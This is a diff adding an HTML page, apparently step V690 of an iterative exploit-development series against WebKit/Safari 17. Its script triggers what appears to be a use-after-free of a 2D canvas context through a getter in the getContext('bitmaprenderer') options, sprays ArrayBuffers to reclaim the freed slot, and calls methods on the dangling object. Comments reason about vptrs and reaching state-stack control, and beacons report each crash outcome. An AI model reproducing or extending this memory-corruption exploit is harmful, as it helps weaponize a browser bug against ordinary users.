@@ -1,0 +1,225 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>V690 content vs call-path</title></head>
+<body><pre id="out">V690 — is the crash the zeroed object, or the call path itself?</pre>
+<script>
+/* V690
+ *
+ * V689 result: js (pure JS) survived, but lw0 / restore / save / bg / attr /
+ * canvas ALL crashed on an AB(768)-owned slot.
+ *
+ * WK 2.40 source (Safari 17) says three of those bodies CANNOT crash:
+ *   getContextAttributes() { return m_settings; }        (plain struct copy)
+ *   setLineWidth(0)        -> early return, no state read
+ *   save()                 -> ++m_unrealizedSaveCount    (no deref)
+ * Yet all three died. So either the crash is not in the body (call path /
+ * wrapped() / a vptr test inside the binding), or the slot keeps being
+ * re-used by something else before the call.
+ *
+ * This probe separates the two by NOT spraying and by removing every beacon
+ * between the free and the action:
+ *
+ *   OBOOT (sync) -> trigger -> [action] -> OSTEP (sync)
+ *   OFAIL is sent instead of OSTEP if the trigger did not produce both
+ *   contexts, so:
+ *      OSTEP        = trigger ok AND action survived
+ *      OFAIL        = trigger failed (no info about the action)
+ *      neither      = the action crashed
+ *
+ * ops:
+ *   live     no spray; 24 fresh 2d contexts, find the alias, save()+lw=42
+ *            -> control: proves a call works when the slot is a live object
+ *   nsAttr   no spray; getContextAttributes()  (body cannot touch memory)
+ *   nsSave   no spray; save()                  (body is a ++)
+ *   nsCanvas no spray; ctx.canvas              (reads m_canvas at +32)
+ *   nsLw     no spray; lineWidth / globalAlpha (derefs state buffer)
+ *   abAttr   spray 16 x AB(768); getContextAttributes()
+ *            -> if THIS crashes but nsAttr survives, the zeroed vptr/slot is
+ *               the wall (getContextAttributes needs no field access)
+ *
+ * Reading:
+ *   nsAttr SURVIVES + abAttr crashes -> valid vptr (or m_settings) matters:
+ *        the destructor-left object is still callable, the AB copy is not.
+ *   nsAttr CRASHES too               -> every entry into the dead wrapper dies
+ *        before the body: the 2D method route is dead, pivot.
+ *   nsLw returns 0x400921f9f01b866e (3.14159) or 0x3fd8000000000000 (0.375)
+ *        -> the freed object still holds a valid m_stateStack buffer and the
+ *           destructor does NOT null it: state-stack control is reachable.
+ */
+'use strict';
+var PARAM = {};
+try {
+  var parts = location.search.replace(/^\?/, '').split('&');
+  for (var qi = 0; qi < parts.length; qi++) {
+    if (!parts[qi]) continue;
+    var kv = parts[qi].split('=');
+    PARAM[kv[0]] = decodeURIComponent(kv[1] || '');
+  }
+} catch (e) {}
+
+var MODE = PARAM.op || 'live';
+var NAB  = parseInt(PARAM.n || '16', 10);
+var KCTX = parseInt(PARAM.k || '24', 10);
+var SPRAY = (MODE === 'abAttr' || MODE === 'abSave');
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+
+function st() {
+  try { if (window.localStorage) return window.localStorage; } catch (e) {}
+  try { if (window.sessionStorage) return window.sessionStorage; } catch (e) {}
+  return null;
+}
+var ST = st();
+function stGet(k) { try { return ST ? ST.getItem(k) : null; } catch (e) { return null; } }
+function stSet(k, v) { try { if (ST) ST.setItem(k, v); } catch (e) {} }
+
+function bk(tag, body) {
+  try { new Image().src = '/beacon/V690-' + tag + '?d=' + encodeURIComponent(String(body).slice(0, 700)) + '&t=' + Date.now(); } catch (e) {}
+}
+function bks(tag, body) {
+  var u = '/beacon/V690-' + tag + '?d=' + encodeURIComponent(String(body).slice(0, 700)) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); } catch (e) {}
+}
+
+function clearOnce() {
+  var n = 0, pref = ['v683c_', 'v684c_', 'v685c_', 'v686c_', 'v687c_', 'v688c_', 'v689c_', 'v690c_'];
+  try {
+    var keys = [];
+    for (var k = 0; k < ST.length; k++) keys.push(ST.key(k));
+    for (var j = 0; j < keys.length; j++) {
+      for (var p = 0; p < pref.length; p++) {
+        if (keys[j] && keys[j].indexOf(pref[p]) === 0) { ST.removeItem(keys[j]); n++; break; }
+      }
+    }
+  } catch (e) {}
+  return n;
+}
+
+function d2hex(v) {
+  var b = new ArrayBuffer(8), f = new Float64Array(b), u = new Uint32Array(b);
+  f[0] = v;
+  return '0x' + ('00000000' + u[1].toString(16)).slice(-8) + ('00000000' + u[0].toString(16)).slice(-8);
+}
+
+if (MODE === 'reset' || PARAM.reset === '1') {
+  var cn = clearOnce();
+  bks('ORESET', 'cleared=1,once=' + cn);
+  say('all guards cleared. Reload the index.');
+}
+
+if (MODE !== 'reset') {
+  var onceKey = 'v690c_' + MODE;
+  var once = PARAM.once === '1';
+  var blocked = false;
+  if (once) {
+    if (stGet(onceKey) === '1') blocked = true;
+    else stSet(onceKey, '1');
+  }
+
+  if (blocked) {
+    bks('OBLOCK', 'op=' + MODE);
+    say('BLOCKED by once=1 for op=' + MODE + ' (tap RESET)');
+  } else {
+    setTimeout(function () { bk('OLATE', 'op=' + MODE + ',alive=1'); }, 2500);
+
+    bks('OBOOT', 'op=' + MODE + ',n=' + (SPRAY ? NAB : 0) + ',once=' + (once ? 1 : 0));
+
+    var canvas = document.createElement('canvas');
+    canvas.width = 1; canvas.height = 1;
+    document.body.appendChild(canvas);
+    window._v690canvas = canvas;
+
+    var savedCtx = null;
+    var dict = {};
+    Object.defineProperty(dict, 'alpha', {
+      get: function () {
+        var ctx = canvas.getContext('2d');
+        if (!ctx) return true;
+        savedCtx = ctx;
+        window._v690ctx = ctx;
+        try { ctx.lineWidth = 3.14159; ctx.globalAlpha = 0.375; } catch (eI) {}
+        return true;
+      }
+    });
+
+    var bmpCtx = null;
+    try { bmpCtx = canvas.getContext('bitmaprenderer', dict); } catch (eJ) {}
+
+    if (!savedCtx || !bmpCtx) {
+      bks('OFAIL', 'op=' + MODE + ',bmp=' + (bmpCtx ? 1 : 0) + ',inner=' + (savedCtx ? 1 : 0));
+      say('ABORT: trigger failed');
+    } else {
+      var abs = [];
+      if (SPRAY) {
+        for (var i = 0; i < NAB; i++) abs.push(new ArrayBuffer(768));
+        window._v690abs = abs;
+        bks('OSPRAY', 'op=' + MODE + ',made=' + abs.length);
+      }
+
+      var res = '';
+      if (MODE === 'live') {
+        var ckeep = [], cmade = 0, hit = -1, c;
+        for (c = 0; c < KCTX; c++) {
+          var cc = document.createElement('canvas');
+          cc.width = 1; cc.height = 1;
+          var cx = null;
+          try { cx = cc.getContext('2d'); } catch (eT) {}
+          if (cx) {
+            try { cx.lineWidth = 200 + cmade; } catch (eU) {}
+            ckeep.push(cc);
+            cmade++;
+          }
+        }
+        window._v690keep = ckeep;
+        try {
+          for (c = 0; c < cmade; c++) {
+            if (savedCtx.canvas === ckeep[c]) { hit = c; break; }
+          }
+        } catch (eV) { res = 'E!canvas:' + (eV.name || 'err'); }
+        if (!res) {
+          if (hit < 0) {
+            res = 'hit=-1,made=' + cmade;
+          } else {
+            try {
+              savedCtx.lineWidth = 42;
+              savedCtx.save();
+              res = 'hit=' + hit + ',lw=' + d2hex(savedCtx.lineWidth);
+            } catch (eW) { res = 'hit=' + hit + ',E!' + (eW.name || 'err'); }
+          }
+        }
+
+      } else if (MODE === 'nsAttr' || MODE === 'abAttr') {
+        try {
+          var at = savedCtx.getContextAttributes();
+          res = 'alpha=' + at.alpha + ',desync=' + at.desynchronized;
+        } catch (e1) { res = 'E!' + (e1.name || 'err'); }
+
+      } else if (MODE === 'nsSave' || MODE === 'abSave') {
+        try { savedCtx.save(); res = 'save=ok'; }
+        catch (e2) { res = 'E!' + (e2.name || 'err'); }
+
+      } else if (MODE === 'nsCanvas') {
+        try {
+          var cv = savedCtx.canvas;
+          res = 'canvas=' + (cv ? String(cv.tagName) : 'null');
+        } catch (e3) { res = 'E!' + (e3.name || 'err'); }
+
+      } else if (MODE === 'nsLw') {
+        try {
+          var lw = savedCtx.lineWidth;
+          var ga = savedCtx.globalAlpha;
+          res = 'lw=' + d2hex(lw) + ',ga=' + d2hex(ga);
+        } catch (e4) { res = 'E!' + (e4.name || 'err'); }
+
+      } else {
+        res = 'unknown-op';
+      }
+
+      bks('OSTEP', 'op=' + MODE + ',trig=1,' + res);
+      say(MODE + ' -> ' + res);
+    }
+  }
+}
+</script>
+</body></html>
